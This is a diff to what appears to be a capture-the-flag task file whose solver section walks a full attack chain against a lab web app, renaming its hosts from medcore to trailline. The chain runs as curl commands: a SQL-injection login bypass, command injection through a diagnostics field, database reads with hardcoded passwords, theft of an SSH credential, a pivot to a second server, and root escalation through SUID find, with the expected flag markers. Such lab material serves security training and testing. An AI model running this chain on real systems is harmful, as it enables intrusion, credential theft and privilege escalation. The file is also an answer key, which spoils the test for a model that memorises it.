@@ -19,7 +19,7 @@ solver:
     command: curl -s http://{target.webapp}/robots.txt
     expect: /admin-portal/
   - name: SQL injection bypasses login authentication
-    command: curl -s -c /tmp/mdc-jar -d "username=' UNION SELECT 1,'admin','x','admin@medcore.com','admin'-- -&password=x" -L http://{target.webapp}/admin-portal/login 2>&1
+    command: curl -s -c /tmp/mdc-jar -d "username=' UNION SELECT 1,'admin','x','admin@trailline.com','admin'-- -&password=x" -L http://{target.webapp}/admin-portal/login 2>&1
     expect: 1nj3ct
   - name: Dashboard displays first assessment token
     command: curl -s -b /tmp/mdc-jar http://{target.webapp}/admin-portal/dashboard 2>&1 | grep -o '1nj3ct'
@@ -28,20 +28,20 @@ solver:
     command: curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; id' http://{target.webapp}/admin-portal/diagnostics 2>&1
     expect: www-data
   - name: Application tier reaches the database and reads token 2
-    command: curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; mysql -h medcore-db -u mdc_admin -p"Mdc_DB_Pr0d#2025" -N -e "SELECT value FROM medcore.audit_tokens WHERE name=\"assessment\""' http://{target.webapp}/admin-portal/diagnostics 2>&1
+    command: curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; mysql -h trailline-db -u mdc_admin -p"Mdc_DB_Pr0d#2025" -N -e "SELECT value FROM trailline.audit_tokens WHERE name=\"assessment\""' http://{target.webapp}/admin-portal/diagnostics 2>&1
     expect: d4t4b4s3
   - name: SSH credentials are readable from the database
-    command: curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; mysql -h medcore-db -u mdc_admin -p"Mdc_DB_Pr0d#2025" -N -e "SELECT value FROM medcore.system_config WHERE key_name=\"PROC_SSH_PASS\""' http://{target.webapp}/admin-portal/diagnostics 2>&1
+    command: curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; mysql -h trailline-db -u mdc_admin -p"Mdc_DB_Pr0d#2025" -N -e "SELECT value FROM trailline.system_config WHERE key_name=\"PROC_SSH_PASS\""' http://{target.webapp}/admin-portal/diagnostics 2>&1
     expect: Pr0c_SSH_2025#
   - name: Pivot from the application tier to the processing server
-    command: curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@medcore-proc "cat /home/svcproc/marker.txt"' http://{target.webapp}/admin-portal/diagnostics 2>&1
+    command: curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@trailline-proc "cat /home/svcproc/marker.txt"' http://{target.webapp}/admin-portal/diagnostics 2>&1
     expect: p1v0t
   - name: Escalate via SUID find and read token 4
-    command: curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@medcore-proc "find . -exec cat /root/flag.txt \; -quit"' http://{target.webapp}/admin-portal/diagnostics 2>&1
+    command: curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@trailline-proc "find . -exec cat /root/flag.txt \; -quit"' http://{target.webapp}/admin-portal/diagnostics 2>&1
     expect: r00t3d
   - name: Assemble the assessment flag from the four live markers
-    command: t1=$(curl -s -b /tmp/mdc-jar http://{target.webapp}/admin-portal/dashboard | grep -o '1nj3ct' | head -1); t2=$(curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; mysql -h medcore-db -u mdc_admin -p"Mdc_DB_Pr0d#2025" -N -e "SELECT value FROM medcore.audit_tokens WHERE name=\"assessment\""' http://{target.webapp}/admin-portal/diagnostics | grep -o 'd4t4b4s3' | head -1); t3=$(curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@medcore-proc "cat /home/svcproc/marker.txt"' http://{target.webapp}/admin-portal/diagnostics | grep -o 'p1v0t' | head -1); t4=$(curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@medcore-proc "find . -exec cat /root/flag.txt \; -quit"' http://{target.webapp}/admin-portal/diagnostics | grep -o 'r00t3d' | head -1); printf
-      'OCR{%s_%s_%s_%s}\n' "$t1" "$t2" "$t3" "$t4"
+    command: t1=$(curl -s -b /tmp/mdc-jar http://{target.webapp}/admin-portal/dashboard | grep -o '1nj3ct' | head -1); t2=$(curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; mysql -h trailline-db -u mdc_admin -p"Mdc_DB_Pr0d#2025" -N -e "SELECT value FROM trailline.audit_tokens WHERE name=\"assessment\""' http://{target.webapp}/admin-portal/diagnostics | grep -o 'd4t4b4s3' | head -1); t3=$(curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@trailline-proc "cat /home/svcproc/marker.txt"' http://{target.webapp}/admin-portal/diagnostics | grep -o 'p1v0t' | head -1); t4=$(curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@trailline-proc "find . -exec cat /root/flag.txt \; -quit"' http://{target.webapp}/admin-portal/diagnostics | grep -o 'r00t3d' | head
+      -1); printf 'OCR{%s_%s_%s_%s}\n' "$t1" "$t2" "$t3" "$t4"
     expect: '{flag}'
 expected_flag_count: 1
 expected_flag: '{flag}'
